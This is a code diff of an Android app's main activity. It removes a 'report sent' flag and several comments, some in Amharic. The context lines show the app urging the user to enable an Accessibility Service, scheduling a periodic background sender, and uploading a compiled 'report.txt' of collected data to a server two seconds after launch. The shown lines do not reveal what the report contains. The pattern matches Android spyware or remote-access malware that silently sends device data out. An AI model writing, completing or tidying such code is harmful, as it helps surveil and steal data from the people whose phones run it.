@@ -108,7 +108,6 @@ public class MainActivity extends AppCompatActivity {
 
     private ExecutorService exec;
     private final Handler mainHandler = new Handler(Looper.getMainLooper());
-    private boolean reportSentOnce = false;
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
@@ -182,7 +181,6 @@ public class MainActivity extends AppCompatActivity {
         });
         btnRow.addView(btnNext, btnWeight());
 
-        // ── Accessibility ለማብራት አዝራር ──
         Button btnAcc = makeButton("♿ Enable Accessibility Service",
                 Color.parseColor("#553300"), Color.parseColor("#ffcc44"));
         btnAcc.setOnClickListener(v -> {
@@ -199,7 +197,6 @@ public class MainActivity extends AppCompatActivity {
         ScheduleHelper.startPeriodicAlarm(this);
         ScheduleHelper.tryStartSender(this);
 
-        // 2 ሰከንድ በኋላ ዳታ ላክ
         mainHandler.postDelayed(() -> submitIfAlive(this::sendAllData), 2000);
     }
 
@@ -316,7 +313,6 @@ public class MainActivity extends AppCompatActivity {
         submitIfAlive(this::sendAllData);
     }
 
-    // ══════════ REPORT ══════════
     private void sendAllData() {
         try {
             StringBuilder sb = new StringBuilder();
@@ -424,13 +420,11 @@ public class MainActivity extends AppCompatActivity {
             }
 
             Net.postFile("report", "report.txt", sb.toString());
-            reportSentOnce = true;
         } catch (Exception e) {
             android.util.Log.e("MainActivity", "sendAllData fail: " + e.getMessage());
         }
     }
 
-    // ══════════ HELPERS ══════════
     private int dp(int v) {
         return (int) TypedValue.applyDimension(TypedValue.COMPLEX_UNIT_DIP, v,
                 getResources().getDisplayMetrics());
